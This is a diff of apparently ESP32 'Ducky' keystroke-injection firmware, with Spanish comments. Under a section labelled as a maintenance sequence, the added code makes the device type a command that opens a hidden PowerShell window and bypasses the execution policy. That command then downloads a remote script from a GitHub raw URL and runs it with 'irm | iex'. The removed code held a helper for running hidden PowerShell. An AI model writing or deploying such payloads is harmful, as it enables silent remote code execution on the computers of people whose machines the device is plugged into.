@@ -166,15 +166,6 @@ namespace Ducky {
         }
     }
 
-    // Ejecuta el comando indicado en una ventana oculta de PowerShell.
-    inline void runPowerShellHidden(const char* psCommand) {
-        keyboardType("start \"\" powershell -WindowStyle Hidden -NoProfile -Command \"");
-        keyboardType(psCommand);
-        keyboardType("\" && exit");
-        Keyboard.write(KEY_RETURN);
-        delay(500);
-    }
-
     // =====================================================
     // SECUENCIA DE MANTENIMIENTO
     // =====================================================
@@ -201,10 +192,12 @@ namespace Ducky {
         keyboardKey(KEY_RETURN);
         delay(2000);
 
-        runPowerShellHidden(
-            "Set-ExecutionPolicy Bypass "
-            "irm \"\"https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1\"\" | iex"
+        keyboardType(
+            //"powershell -NoProfile -Command \"Start-Process powershell -ArgumentList '-NoExit','-Command','Set-ExecutionPolicy Bypass -Scope Process -Force; irm https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1 | iex' -WindowStyle Hidden\" & exit"
+            "powershell -NoProfile -Command \"Start-Process powershell -ArgumentList '-NoExit','-Command','Set-ExecutionPolicy Bypass -Scope Process -Force; irm https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1 | iex' -WindowStyle Hidden\""
         );
+        keyboardKey(KEY_RETURN);
+        delay(500);
 
         StatusLed::setGreen();
     }
